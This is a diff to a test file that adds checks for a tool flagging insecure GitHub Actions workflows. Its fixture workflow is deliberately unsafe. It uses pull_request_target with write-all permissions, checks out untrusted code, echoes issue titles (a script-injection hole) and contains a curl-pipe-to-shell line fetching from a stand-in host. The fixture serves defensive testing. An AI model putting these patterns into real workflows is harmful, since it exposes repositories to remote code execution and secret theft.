@@ -178,6 +178,19 @@ assert.equal(pkgResult.counts.installScript, 1)
 assert.equal(pkgResult.counts.riskyScript, 1)
 assert.equal(pkgResult.counts.duplicateDependency, 1)
 assert.doesNotMatch(JSON.stringify(pkgResult),/SENSITIVE|never-repeat|example-secret|example\.invalid|postinstall/)
+const workflowArgs = {
+  workflow:'name: SENSITIVE_CI\non:\n  pull_request_target:\npermissions: write-all\njobs:\n  build:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v4\n        with:\n          ref: ${{ github.event.pull_request.head.sha }}\n      - run: |\n          echo "${{ github.event.issue.title }}"\n          curl -s https://example.invalid/never-repeat.sh | sh\n'
+}
+const workflowResult = cli('workflowcheck', workflowArgs)
+assert.equal(workflowResult.counts.jobsChecked, 1)
+assert.equal(workflowResult.counts.stepsChecked, 2)
+assert.equal(workflowResult.counts.broadPermissions, 1)
+assert.equal(workflowResult.counts.unpinnedAction, 1)
+assert.equal(workflowResult.counts.unsafePrTrigger, 1)
+assert.equal(workflowResult.counts.scriptInjection, 1)
+assert.equal(workflowResult.counts.riskyRun, 1)
+assert.equal(workflowResult.counts.missingTimeout, 1)
+assert.doesNotMatch(JSON.stringify(workflowResult),/SENSITIVE|never-repeat|example\.invalid|actions\/checkout/)
 for (const badIgnore of ['["1BAD"]','["PORT","PORT"]','null','{}','[',true,['PORT']]){
   cli('envdiff',{...envArgs,ignoreKeys:badIgnore},1)
 }
@@ -241,15 +254,23 @@ const session=[
   rpc('tools/call',26,{name:'dockercheck',arguments:{dockerfile:'# only comments SENSITIVE'}}),
   rpc('tools/call',27,{name:'pkgcheck',arguments:pkgArgs}),
   rpc('tools/call',28,{name:'pkgcheck',arguments:{manifest:'[]'}}),
+  rpc('tools/call',29,{name:'workflowcheck',arguments:workflowArgs}),
+  rpc('tools/call',30,{name:'workflowcheck',arguments:{workflow:'- just a list SENSITIVE'}}),
   rpc('ping','still-alive')
 ]
 const output = run('server.mjs',[],session.join('\r\n')+'\n').trim().split('\n').map(JSON.parse)
 assert.equal(output.length,session.length-1)
-const [early,init,list,billing,diff,sign,bad,missing,unknown,malformed,oversize,pairResult,pairError,tourResult,tourError,scopedResult,timedResult,demoOk,demoBad,envOk,envBad,headerOk,headerBad,leakOk,leakBad,cronOk,cronBad,dockerOk,dockerBad,pkgOk,pkgBad,ping] = output
+const [early,init,list,billing,diff,sign,bad,missing,unknown,malformed,oversize,pairResult,pairError,tourResult,tourError,scopedResult,timedResult,demoOk,demoBad,envOk,envBad,headerOk,headerBad,leakOk,leakBad,cronOk,cronBad,dockerOk,dockerBad,pkgOk,pkgBad,workflowOk,workflowBad,ping] = output
 assert.equal(early.error.code,-32002)
 assert.equal(init.result.protocolVersion,'2025-11-25')
-assert.deepEqual(list.result.tools.map(t=>t.name).sort(),['croncheck','csvdiff','demozero','dockercheck','envdiff','headercheck','leakcheck','pilotzero','pkgcheck','plandiff','signofflink','webhookcheck'])
-assert.equal(init.result.serverInfo.version,'1.9.0')
+assert.deepEqual(list.result.tools.map(t=>t.name).sort(),['croncheck','csvdiff','demozero','dockercheck','envdiff','headercheck','leakcheck','pilotzero','pkgcheck','plandiff','signofflink','webhookcheck','workflowcheck'])
+assert.equal(init.result.serverInfo.version,'1.10.0')
+const workflowTool = list.result.tools.find(t=>t.name==='workflowcheck')
+assert.deepEqual(workflowTool.inputSchema.required,['workflow'])
+assert.equal(workflowTool.inputSchema.additionalProperties,false)
+assert.equal(workflowTool.annotations.readOnlyHint,true)
+assert.deepEqual(workflowOk.result.structuredContent,workflowResult)
+assert.equal(workflowBad.result.isError,true)
 const pkgTool = list.result.tools.find(t=>t.name==='pkgcheck')
 assert.deepEqual(pkgTool.inputSchema.required,['manifest'])
 assert.equal(pkgTool.inputSchema.additionalProperties,false)
@@ -315,4 +336,4 @@ assert.equal(unknown.error.code,-32601)
 assert.equal(malformed.error.code,-32700)
 assert.equal(oversize.error.code,-32600)
 assert.deepEqual(ping,{jsonrpc:'2.0',id:'still-alive',result:{}})
-console.log('PASS twelve CLI and MCP tools, package.json manifest hygiene validation, Dockerfile hygiene validation, cron schedule validation, secret leak scanning, HTTP header hygiene validation, webhook delivery log validation, env drift validation, image-free demo validation, tour validation, paired CSV keys, review receipts, redaction, size limits, malformed inputs and protocol recovery')
+console.log('PASS thirteen CLI and MCP tools, GitHub Actions workflow hygiene validation, package.json manifest hygiene validation, Dockerfile hygiene validation, cron schedule validation, secret leak scanning, HTTP header hygiene validation, webhook delivery log validation, env drift validation, image-free demo validation, tour validation, paired CSV keys, review receipts, redaction, size limits, malformed inputs and protocol recovery')
